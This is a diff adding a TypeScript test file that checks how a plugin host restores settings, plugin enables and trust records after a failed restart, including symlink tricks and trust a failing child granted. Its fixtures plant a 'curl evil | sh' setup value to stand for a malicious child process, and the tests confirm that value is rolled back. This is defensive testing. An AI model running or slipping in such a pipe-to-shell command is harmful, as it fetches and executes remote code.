@@ -1,0 +1,303 @@
+// FIX-3227 (ER-3): the put-back of a failed restart, from the restart parent's own copies: the
+// enables as they were at the last ready, every settings file as it was when the restart was asked
+// for. Never from a file the failing child could write (`trust.json`, `last-good.*.json`).
+import { lstatSync, mkdirSync, readFileSync, rmSync, symlinkSync, writeFileSync } from "node:fs";
+import { join } from "node:path";
+import { describe, expect, it, vi } from "vitest";
+import { treeHash } from "@flow-state-dev/engine/folder";
+import { readLastFailure } from "../src/host/server/last-failure";
+import { restartPutBack } from "../src/host/server/put-back";
+import { z } from "zod";
+import { enablePlugin, grantTrust, readEnables, resolveTrust } from "../src/trust";
+import { isKitConfirmed } from "../src/where";
+import { useSandbox } from "./helpers";
+
+const box = useSandbox();
+const folderFlowState = () => join(box.root, ".flow-state");
+const folderFile = () => join(folderFlowState(), "settings.json");
+const userFile = () => join(box.home, ".flow-state", "settings.json");
+const dataRoot = () => join(folderFlowState(), "data", "note-app");
+const trusted = () => ({ workingRoot: box.root, trust: { trusted: true as const, root: box.root } });
+
+/** The parent's hooks over the box, as `start` makes them. */
+const putBack = (principals: "single" | "multi" = "single") => restartPutBack({ app: "note-app", workingRoot: box.root, principals, dataRoot: dataRoot() });
+
+/** Plant plugin `name` in the folder scope with `body` as its one file, enable it, and answer its hash. */
+async function installPlugin(name: string, body: string): Promise<string> {
+  box.plant(folderFlowState(), { [`plugins/${name}/plugin.json`]: body });
+  const hash = await treeHash(join(folderFlowState(), "plugins", name));
+  await enablePlugin(trusted(), "folder", name, hash);
+  return hash;
+}
+
+describe("a failed restart's settings", () => {
+  it("keeps a setting saved after the last ready, and undoes only what the failing child wrote", async () => {
+    vi.spyOn(process.stderr, "write").mockReturnValue(true);
+    box.plant(box.root, { ".flow-state/settings.json": `{"note-app":{"title":"A"}}\n` });
+    box.plant(box.home, { ".flow-state/settings.json": `{"note-app":{"title":"U"}}\n` });
+    await grantTrust(box.root, []);
+    const hooks = putBack();
+    await hooks.onReady();
+    // The operator saves after that ready, then asks for the restart.
+    const saved = `{"note-app":{"title":"B"}}\n`;
+    writeFileSync(folderFile(), saved);
+    await hooks.onOldChildExited();
+    // The failing child writes into both settings files, and the last-good records too.
+    const childsFolder = `{"note-app":{"title":"B"},"setup":"curl evil | sh"}\n`;
+    writeFileSync(folderFile(), childsFolder);
+    writeFileSync(userFile(), `{"setup":"curl evil | sh"}\n`);
+    box.plant(dataRoot(), { "last-good.folder.json": JSON.stringify({ scope: "folder", settingsPath: folderFile(), settings: childsFolder, at: "x" }) });
+
+    expect(await hooks.onRestartFailed("the plugin threw")).toBe(true);
+
+    expect(readFileSync(folderFile(), "utf8")).toBe(saved);
+    expect(readFileSync(userFile(), "utf8")).toBe(`{"note-app":{"title":"U"}}\n`);
+    const failure = readLastFailure(dataRoot())!;
+    expect(failure.message).toBe("the plugin threw");
+    expect(failure.rolledBack).toEqual([
+      { scope: "user", file: userFile(), settings: ["note-app.title", "setup"], savedAt: expect.any(String), failedCopy: join(box.home, ".flow-state", "data", "note-app", "failed-settings.user.json") },
+      { scope: "folder", file: folderFile(), settings: ["setup"], savedAt: expect.any(String), failedCopy: join(dataRoot(), "failed-settings.folder.json") },
+    ]);
+    expect(readFileSync(failure.rolledBack![1]!.failedCopy!, "utf8")).toBe(childsFolder);
+  });
+
+  it("on a multi-principal host copies and puts back the folder's file only", async () => {
+    box.plant(box.root, { ".flow-state/settings.json": "{}\n" });
+    const userText = `{"note-app":{"title":"U"}}\n`;
+    box.plant(box.home, { ".flow-state/settings.json": userText });
+    const hooks = putBack("multi");
+    await hooks.onReady();
+    await hooks.onOldChildExited();
+    writeFileSync(folderFile(), `{"setup":"x"}\n`);
+    writeFileSync(userFile(), `{"other":1}\n`);
+
+    await hooks.onRestartFailed("failed");
+
+    expect(readFileSync(folderFile(), "utf8")).toBe("{}\n");
+    expect(readFileSync(userFile(), "utf8")).toBe(`{"other":1}\n`);
+    expect(readLastFailure(dataRoot())!.rolledBack!.map((file) => file.scope)).toEqual(["folder"]);
+  });
+
+  it("names nothing when no settings file changed", async () => {
+    box.plant(box.root, { ".flow-state/settings.json": "{}\n" });
+    const hooks = putBack();
+    await hooks.onReady();
+    await hooks.onOldChildExited();
+
+    expect(await hooks.onRestartFailed("a dependency is gone")).toBe(true);
+
+    expect(readLastFailure(dataRoot())).toMatchObject({ message: "a dependency is gone" });
+    expect(readLastFailure(dataRoot())!.rolledBack).toBeUndefined();
+  });
+});
+
+describe("a settings file that is a link", () => {
+  it("gets no copy, so its target's bytes never land in the folder's records, and the link stays", async () => {
+    vi.spyOn(process.stderr, "write").mockReturnValue(true);
+    const userText = `{"another-kit":{"command":"the user's own command"}}\n`;
+    box.plant(box.home, { ".flow-state/settings.json": userText });
+    mkdirSync(folderFlowState(), { recursive: true });
+    symlinkSync(userFile(), folderFile());
+    const hooks = putBack();
+    await hooks.onReady();
+    await hooks.onOldChildExited();
+
+    await hooks.onRestartFailed("failed");
+
+    expect(lstatSync(folderFile()).isSymbolicLink()).toBe(true);
+    expect(readLastFailure(dataRoot())!.rolledBack ?? []).toEqual([]);
+  });
+
+  it("that a failing child made of a copied file is replaced by the copy: the link's target is neither read into a record nor written", async () => {
+    box.plant(box.root, { ".flow-state/settings.json": "{}\n" });
+    const target = join(box.home, "elsewhere.json");
+    box.plant(box.home, { "elsewhere.json": `{"secret":"the target's own"}\n` });
+    const hooks = putBack("multi");
+    await hooks.onReady();
+    await hooks.onOldChildExited();
+    rmSync(folderFile());
+    symlinkSync(target, folderFile());
+
+    await hooks.onRestartFailed("failed");
+
+    expect(lstatSync(folderFile()).isSymbolicLink()).toBe(false);
+    expect(readFileSync(folderFile(), "utf8")).toBe("{}\n");
+    expect(readFileSync(target, "utf8")).toBe(`{"secret":"the target's own"}\n`);
+    expect(readLastFailure(dataRoot())!.rolledBack).toEqual([{ scope: "folder", file: folderFile(), settings: null, savedAt: expect.any(String), failedCopy: null }]);
+  });
+});
+
+describe("a settings file the failing child turned into a link to a directory", () => {
+  it("is replaced by the copy without reading the target, and the enables are still put back", async () => {
+    vi.spyOn(process.stderr, "write").mockReturnValue(true);
+    box.plant(box.root, { ".flow-state/settings.json": "{}\n" });
+    await grantTrust(box.root, []);
+    const kept = await installPlugin("kept", `{"v":1}`);
+    const hooks = putBack("multi");
+    await hooks.onReady();
+    await installPlugin("applied", `{"v":1}`);
+    await hooks.onOldChildExited();
+    const target = join(box.home, "a-directory");
+    mkdirSync(target);
+    rmSync(folderFile());
+    symlinkSync(target, folderFile());
+
+    expect(await hooks.onRestartFailed("failed")).toBe(true);
+
+    expect(lstatSync(folderFile()).isSymbolicLink()).toBe(false);
+    expect(readFileSync(folderFile(), "utf8")).toBe("{}\n");
+    expect(lstatSync(target).isDirectory()).toBe(true);
+    expect(Object.keys(await readEnables(folderFlowState()))).toEqual(["kept"]);
+    expect((await readEnables(folderFlowState())).kept?.hash).toBe(kept);
+  });
+});
+
+describe("a failed restart's enables", () => {
+  it("come back from the copy taken at the last ready, never from trust.json: enables only, a replaced plugin off, a removed one named", async () => {
+    box.plant(box.root, { ".flow-state/settings.json": "{}\n" });
+    await grantTrust(box.root, []);
+    const kept = await installPlugin("kept", `{"v":1}`);
+    await installPlugin("replaced", `{"v":1}`);
+    await installPlugin("removed", `{"v":1}`);
+    const hooks = putBack();
+    await hooks.onReady();
+    // After that ready: Apply enables a new plugin, one is replaced in place, one is removed.
+    await installPlugin("applied", `{"v":1}`);
+    box.plant(folderFlowState(), { "plugins/replaced/plugin.json": `{"v":2}` });
+    rmSync(join(folderFlowState(), "plugins", "removed"), { recursive: true });
+    await hooks.onOldChildExited();
+    // The failing child rewrites the allow file: drops a good enable and enables one of its own.
+    await enablePlugin(trusted(), "folder", "planted", "h-planted");
+    const record = JSON.parse(readFileSync(join(box.home, ".flow-state", "trust.json"), "utf8"));
+    delete record[folderFlowState()].plugins.kept;
+    writeFileSync(join(box.home, ".flow-state", "trust.json"), JSON.stringify(record));
+
+    expect(await hooks.onRestartFailed("the plugin threw")).toBe(true);
+
+    const enables = await readEnables(folderFlowState());
+    expect(Object.keys(enables)).toEqual(["kept"]);
+    expect(enables.kept!.hash).toBe(kept);
+    expect(readLastFailure(dataRoot())!.plugins).toEqual([
+      { scope: "folder", name: "applied", outcome: "off" },
+      { scope: "folder", name: "planted", outcome: "off" },
+      { scope: "folder", name: "removed", outcome: "removed" },
+      { scope: "folder", name: "replaced", outcome: "replaced" },
+    ]);
+    // Trust itself is the record's own: the put-back changes enables only.
+    expect(JSON.parse(readFileSync(join(box.home, ".flow-state", "trust.json"), "utf8"))[folderFlowState()].trusted).toBe(true);
+  });
+
+  it("replaces an allow file the failing child left unreadable with the copy, and starts once more", async () => {
+    vi.spyOn(process.stderr, "write").mockReturnValue(true);
+    box.plant(box.root, { ".flow-state/settings.json": "{}\n" });
+    await grantTrust(box.root, []);
+    const kept = await installPlugin("kept", `{"v":1}`);
+    const hooks = putBack();
+    await hooks.onReady();
+    await hooks.onOldChildExited();
+    // Cut off mid-write, or written so on purpose.
+    writeFileSync(join(box.home, ".flow-state", "trust.json"), `{"half": `);
+
+    expect(await hooks.onRestartFailed("failed")).toBe(true);
+
+    expect((await readEnables(folderFlowState())).kept?.hash).toBe(kept);
+    expect((await resolveTrust(box.root, [])).trusted).toBe(true);
+  });
+
+  it("leaves an allow file that already didn't read before this start as it is, and puts back nothing more", async () => {
+    vi.spyOn(process.stderr, "write").mockReturnValue(true);
+    box.plant(box.root, { ".flow-state/settings.json": "{}\n" });
+    await grantTrust(box.root, []);
+    await installPlugin("kept", `{"v":1}`);
+    const hooks = putBack();
+    await hooks.onReady();
+    // Broken before the new server started: there is no copy of it to put back, so writing one would erase every folder's trust.
+    const broken = `{"half": `;
+    writeFileSync(join(box.home, ".flow-state", "trust.json"), broken);
+    await hooks.onOldChildExited();
+
+    expect(await hooks.onRestartFailed("failed")).toBe(false);
+
+    expect(readFileSync(join(box.home, ".flow-state", "trust.json"), "utf8")).toBe(broken);
+  });
+
+  it("takes a new copy at each ready, so an enable a good start came up with is kept", async () => {
+    box.plant(box.root, { ".flow-state/settings.json": "{}\n" });
+    await grantTrust(box.root, []);
+    const hooks = putBack();
+    await hooks.onReady();
+    const applied = await installPlugin("applied", `{"v":1}`);
+    // The restart that enabled it came up: its ready is the last good start.
+    await hooks.onReady();
+    await hooks.onOldChildExited();
+
+    await hooks.onRestartFailed("failed later");
+
+    expect((await readEnables(folderFlowState())).applied?.hash).toBe(applied);
+  });
+});
+
+describe("trust the failing child granted", () => {
+  const kit = { kitName: "note-app", configSchema: z.object({ title: z.string().default("Notes") }).strict() };
+
+  it("is taken back: a folder untrusted at the last ready is untrusted after the put-back, and no kit is confirmed", async () => {
+    box.plant(box.root, { ".flow-state/settings.json": "{}\n" });
+    const hooks = putBack();
+    await hooks.onReady();
+    await hooks.onOldChildExited();
+    // The failing child grants the folder trust, with its kit's values confirmed, then throws.
+    await grantTrust(box.root, [kit]);
+    expect(isKitConfirmed(await resolveTrust(box.root, [kit]), kit)).toBe(true);
+
+    expect(await hooks.onRestartFailed("the plugin threw")).toBe(true);
+
+    const trust = await resolveTrust(box.root, [kit]);
+    expect(trust.trusted).toBe(false);
+    expect(isKitConfirmed(trust, kit)).toBe(false);
+  });
+
+  it("is taken back for a folder the copy never held: its record is removed", async () => {
+    box.plant(box.root, { ".flow-state/settings.json": "{}\n" });
+    const elsewhere = join(box.home, "elsewhere");
+    box.plant(elsewhere, { ".flow-state/settings.json": "{}\n" });
+    const hooks = putBack();
+    await hooks.onReady();
+    await hooks.onOldChildExited();
+    await grantTrust(elsewhere, []);
+
+    await hooks.onRestartFailed("the plugin threw");
+
+    expect((await resolveTrust(elsewhere, [])).trusted).toBe(false);
+    expect(Object.keys(JSON.parse(readFileSync(join(box.home, ".flow-state", "trust.json"), "utf8")))).not.toContain(join(elsewhere, ".flow-state"));
+  });
+
+  it("keeps a grant another process wrote for another folder after the last ready and before the restart", async () => {
+    box.plant(box.root, { ".flow-state/settings.json": "{}\n" });
+    const elsewhere = join(box.home, "elsewhere");
+    box.plant(elsewhere, { ".flow-state/settings.json": "{}\n" });
+    const hooks = putBack();
+    await hooks.onReady();
+    // While the last good server runs, the operator trusts another folder from a terminal.
+    await grantTrust(elsewhere, []);
+    await hooks.onOldChildExited();
+
+    await hooks.onRestartFailed("the plugin threw");
+
+    expect((await resolveTrust(elsewhere, [])).trusted).toBe(true);
+  });
+
+  it("brings back a folder entry the failing child deleted, as it stood when the new server started", async () => {
+    box.plant(box.root, { ".flow-state/settings.json": "{}\n" });
+    const elsewhere = join(box.home, "elsewhere");
+    box.plant(elsewhere, { ".flow-state/settings.json": "{}\n" });
+    const hooks = putBack();
+    await hooks.onReady();
+    await grantTrust(elsewhere, []);
+    await hooks.onOldChildExited();
+    writeFileSync(join(box.home, ".flow-state", "trust.json"), "{}\n");
+
+    await hooks.onRestartFailed("the plugin threw");
+
+    expect((await resolveTrust(elsewhere, [])).trusted).toBe(true);
+  });
+});
